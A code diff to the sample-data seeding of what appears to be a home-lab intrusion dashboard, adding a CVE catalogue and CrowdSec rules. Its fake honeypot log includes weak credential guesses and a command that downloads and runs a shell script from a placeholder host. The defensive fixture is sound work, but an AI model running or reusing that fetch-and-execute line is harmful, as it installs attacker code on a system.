@@ -25,7 +25,7 @@ async function sample(db: DatabaseSync, call: Call): Promise<void> {
   const now = Date.now(), nets = ['203.0.113', '198.51.100', '192.0.2'], from = ['NL', 'BR', 'US', 'VN', 'IN', 'DE', 'CN', 'RU', 'FR', 'SG'];
   const kinds: [string, string, string, number][] = [ // engine, reason, scenario, attempts
     ['honeypot', 'Tried SSH logins', 'homelab/honeypot', 14], ['honeypot', 'Tried Telnet logins', 'homelab/honeypot', 5], ['honeypot', 'Asked for /.env', 'homelab/honeypot', 3], ['wings', 'Looked for weak spots on a website', 'crowdsecurity/http-probing', 11],
-    ['honeypot', 'Tried Remote Desktop', 'homelab/honeypot', 22], ['plex', 'Failed Plex logins', 'homelab/plex-bf', 6], ['honeypot', 'Opened Redis', 'homelab/honeypot', 1], ['wings', 'Tried SSH logins', 'crowdsecurity/ssh-bf', 9], ['nottonight', 'Guessed at the NotTonight sign-in', 'nottonight/sign-in', 6]];
+    ['honeypot', 'Tried Remote Desktop', 'homelab/honeypot', 22], ['plex', 'Failed Plex logins', 'homelab/plex-bf', 6], ['honeypot', 'Opened Redis', 'homelab/honeypot', 1], ['wings', 'Tried SSH logins', 'crowdsecurity/ssh-bf', 9], ['wings', 'Tried a known security hole (NemesIIS, CVE-2026-142748)', 'crowdsecurity/vpatch-CVE-2026-142748', 2], ['nottonight', 'Guessed at the NotTonight sign-in', 'nottonight/sign-in', 6]];
   const ban = db.prepare('INSERT OR IGNORE INTO bans VALUES (?, ?, ?, ?, ?, ?, ?, ?)'), caught = db.prepare('INSERT OR IGNORE INTO catches VALUES (?, ?, ?, ?, ?)'), past = db.prepare('INSERT INTO history (at, target, text, who) VALUES (?, ?, ?, ?)');
   for (const [name, live, sources] of [['Honeypot host', true, ['honeypot']], ['Media server', true, ['honeypot', 'wings', 'plex']], ['Game server', true, ['honeypot', 'wings']], ['Desktops', false, ['honeypot']]] as const) {
     await call('/api/servers/add', { name });
@@ -60,6 +60,14 @@ async function sample(db: DatabaseSync, call: Call): Promise<void> {
     attack.run(engine, i + 1, at, value, country, hosts[i % 3], reason, scenario, n + (i % 5), Number(i % 9 !== 0));
   }
   for (const [i, b] of (db.prepare("SELECT * FROM bans WHERE source <> '@hand'").all() as { source: string; value: string; since: number; country: string; reason: string; scenario: string; attempts: number }[]).entries()) attack.run(b.source, 1401 + i, b.since, b.value, b.country, hosts[i % 3], b.reason, b.scenario, b.attempts, 1);
+  db.exec("UPDATE attacks SET cve = 'CVE-2026-142748' WHERE scenario LIKE '%CVE-2026-142748'");
+  const hole = db.prepare('INSERT INTO cves VALUES (?, ?, ?, ?, ?)'), rule = db.prepare('INSERT INTO cve_rules VALUES (?, ?, ?, ?)');
+  for (const [id, name, product, added, ransom, log, waf] of [['CVE-2026-142748', 'Microsoft .NET Framework Code Injection Vulnerability', 'Microsoft .NET Framework', '2026-12-09', 1, 0, 1], ['CVE-2021-44228', 'Apache Log4j2 Remote Code Execution Vulnerability', 'Apache Log4j2', '2021-12-10', 1, 1, 0],
+    ['CVE-2023-22515', 'Atlassian Confluence Data Center and Server Broken Access Control Vulnerability', 'Atlassian Confluence', '2023-10-05', 1, 1, 0], ['CVE-2023-4966', 'Citrix NetScaler ADC and NetScaler Gateway Buffer Overflow Vulnerability', 'Citrix NetScaler', '2023-10-18', 1, 0, 0]] as const) {
+    hole.run(id, name, product, added, ransom);
+    if (log) rule.run(id, `crowdsecurity/${id}`, 0, name);
+    if (waf) rule.run(id, `crowdsecurity/vpatch-${id}`, 1, name);
+  }
   db.exec("INSERT OR IGNORE INTO places SELECT value, max(country) FROM (SELECT value, country FROM catches UNION ALL SELECT value, country FROM bans) WHERE country <> '' GROUP BY value");
   // What they did on the honeypot, written the way Cowrie writes it.
   const users = ['root', 'admin', 'root', 'ubuntu', 'root', 'test', 'user'], words = ['123456', 'admin', 'password', '123456', 'root', 'qwerty', '12345678', '1234'], typed = ['uname -a', 'cat /proc/cpuinfo | grep name | wc -l', 'uname -a', 'cd /tmp; wget http://files.example.net/x.sh; sh x.sh', 'ls -la /home', 'free -m', 'whoami'];
